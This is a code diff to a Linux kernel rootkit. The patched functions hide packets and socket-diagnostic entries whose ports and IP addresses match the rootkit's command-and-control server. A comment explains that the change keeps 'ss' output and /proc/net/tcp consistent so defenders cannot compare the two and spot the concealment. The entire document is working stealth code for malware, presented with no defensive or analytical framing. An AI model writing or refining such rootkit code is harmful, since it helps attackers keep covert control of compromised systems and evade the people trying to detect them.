@@ -217,7 +217,9 @@ static notrace int hooked_tpacket_rcv(struct sk_buff *skb, struct net_device *de
             
             tcph = (struct tcphdr *)((u8 *)iph + hdr_len);
             
-            if (is_hidden_port(ntohs(tcph->dest)) || is_hidden_port(ntohs(tcph->source)))
+            if ((is_hidden_port(ntohs(tcph->dest)) ||
+                 is_hidden_port(ntohs(tcph->source))) &&
+                (is_hidden_ipv4(iph->saddr) || is_hidden_ipv4(iph->daddr)))
                 return NET_RX_DROP;
         }
         
@@ -279,8 +281,22 @@ static notrace bool should_hide_inet_diag(struct inet_diag_msg *diag)
     sport = ntohs(diag->id.idiag_sport);
     dport = ntohs(diag->id.idiag_dport);
 
-    if (is_hidden_port(sport) || is_hidden_port(dport))
-        return true;
+    /* Port alone is not enough: /proc/net/tcp (should_hide_sock) hides a
+     * port match only when the peer is the C2 or it is a LISTEN on ANY.
+     * A third-party flow on the hidden port must stay consistent in both
+     * views (otherwise `ss` vs /proc is a direct diff oracle). */
+    if ((is_hidden_port(sport) || is_hidden_port(dport)) &&
+        diag->idiag_state == TCP_LISTEN) {
+        if (diag->idiag_family == AF_INET) {
+            if (diag->id.idiag_src[0] == 0 || diag->id.idiag_dst[0] == 0)
+                return true;
+        } else if (diag->idiag_family == AF_INET6) {
+            struct in6_addr *s6 = (struct in6_addr *)diag->id.idiag_src;
+            struct in6_addr *d6 = (struct in6_addr *)diag->id.idiag_dst;
+            if (ipv6_addr_any(s6) || ipv6_addr_any(d6))
+                return true;
+        }
+    }
 
     if (diag->idiag_family == AF_INET) {
         if (is_hidden_ipv4(diag->id.idiag_src[0]) ||
